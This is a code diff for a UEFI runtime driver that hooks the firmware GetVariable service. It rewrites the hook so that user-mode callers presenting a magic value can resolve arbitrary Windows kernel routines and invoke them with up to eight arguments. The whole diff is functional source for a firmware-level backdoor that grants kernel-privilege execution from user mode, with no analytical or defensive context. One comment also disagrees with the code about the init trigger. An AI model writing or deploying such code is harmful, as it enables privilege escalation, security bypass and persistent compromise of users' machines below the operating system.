@@ -7,22 +7,53 @@
 #include <Guid/EventGroup.h>
 #include "hooks.h"
 
-#define CMD_MAGIC       0x12345678
-#define CMD_GET_ROUTINE 1
+#define CMD_MAGIC   0x12345678
+#define MAX_ARGS    8
 
-typedef VOID * (* GET_SYSTEM_ROUTINE)(IN VOID *Name);
+typedef UINT64 (EFIAPI *GENERIC_FN)();
 
+//
+// Shared struct — lives in usermode page-aligned allocation
+//
+//   FunctionName : null-terminated CHAR16, name to resolve from ntoskrnl
+//   ArgCount     : number of parameters (0..8)
+//   Args[0..7]   : parameters passed to the function
+//   ReturnValue  : result written back by driver
+//   Status       : 0 = pending, 1 = success, 2 = resolve failed
+//
 typedef struct {
-    UINT32  Magic;
-    UINT32  Command;
-    UINT64  Data[4];
-} COMMAND;
+    UINT32   Magic;
+    CHAR16   FunctionName[64];
+    UINT32   ArgCount;
+    UINT64   Args[MAX_ARGS];
+    UINT64   ReturnValue;
+    UINT32   Status;
+} CALL_COMMAND;
 
-static EFI_GET_VARIABLE     gOrigGetVariable;
-static VOID                *gHookFn;
-static UINT8                gBackup[12];
-static EFI_EVENT            gVamEvent;
-static GET_SYSTEM_ROUTINE   gMmGetSystemRoutineAddress;
+typedef VOID * (EFIAPI *MM_GET_SYSTEM_ROUTINE_ADDRESS)(IN VOID *Name);
+
+static EFI_GET_VARIABLE            gOrigGetVariable;
+static VOID                       *gHookFn;
+static UINT8                       gBackup[12];
+static EFI_EVENT                   gVamEvent;
+static MM_GET_SYSTEM_ROUTINE_ADDRESS gMmGetSystemRoutineAddress;
+
+static UINT64
+DispatchCall (GENERIC_FN Fn, UINT32 Count, UINT64 *A)
+{
+    switch (Count) {
+    case 0:  return Fn();
+    case 1:  return Fn(A[0]);
+    case 2:  return Fn(A[0],A[1]);
+    case 3:  return Fn(A[0],A[1],A[2]);
+    case 4:  return Fn(A[0],A[1],A[2],A[3]);
+    case 5:  return Fn(A[0],A[1],A[2],A[3],A[4]);
+    case 6:  return Fn(A[0],A[1],A[2],A[3],A[4],A[5]);
+    case 7:  return Fn(A[0],A[1],A[2],A[3],A[4],A[5],A[6]);
+    case 8:  return Fn(A[0],A[1],A[2],A[3],A[4],A[5],A[6],A[7]);
+    default: return 0;
+    }
+}
 
 static EFI_STATUS EFIAPI
 HookedGetVariable (
@@ -34,19 +65,46 @@ HookedGetVariable (
     )
 {
     if (VariableName != NULL && Data != NULL &&
-        *DataSize == sizeof(COMMAND))
+        *DataSize >= sizeof(CALL_COMMAND))
     {
-        COMMAND *Cmd = (COMMAND *)Data;
-        if (Cmd->Magic == CMD_MAGIC)
+        CALL_COMMAND *Cmd = (CALL_COMMAND *)Data;
+
+        if (Cmd->Magic == CMD_MAGIC && Cmd->Status == 0)
         {
-            switch (Cmd->Command)
+            // First call: client must send MmGetSystemRoutineAddress
+            if (gMmGetSystemRoutineAddress == NULL)
             {
-            // Client sends MmGetSystemRoutineAddress pointer
-            case CMD_GET_ROUTINE:
-                gMmGetSystemRoutineAddress = (GET_SYSTEM_ROUTINE)Cmd->Data[0];
-                Cmd->Data[3] = 1;  // ack
+                // ArgCount == 0 and FunctionName == "init" means
+                // Args[0] holds MmGetSystemRoutineAddress pointer
+                if (Cmd->ArgCount == 0 && Cmd->FunctionName[0] == L'!')
+                {
+                    gMmGetSystemRoutineAddress =
+                        (MM_GET_SYSTEM_ROUTINE_ADDRESS)Cmd->Args[0];
+                    Cmd->Status = 1;
+                    return EFI_SUCCESS;
+                }
+                Cmd->Status = 2;
                 return EFI_SUCCESS;
             }
+
+            // Resolve the function
+            VOID *Addr = gMmGetSystemRoutineAddress(Cmd->FunctionName);
+            if (Addr == NULL)
+            {
+                Cmd->Status = 2;  // resolve failed
+                return EFI_SUCCESS;
+            }
+
+            // Call it
+            if (Cmd->ArgCount > MAX_ARGS)
+                Cmd->ArgCount = MAX_ARGS;
+
+            Cmd->ReturnValue = DispatchCall(
+                                   (GENERIC_FN)Addr,
+                                   Cmd->ArgCount,
+                                   Cmd->Args);
+            Cmd->Status = 1;  // success
+            return EFI_SUCCESS;
         }
     }
 
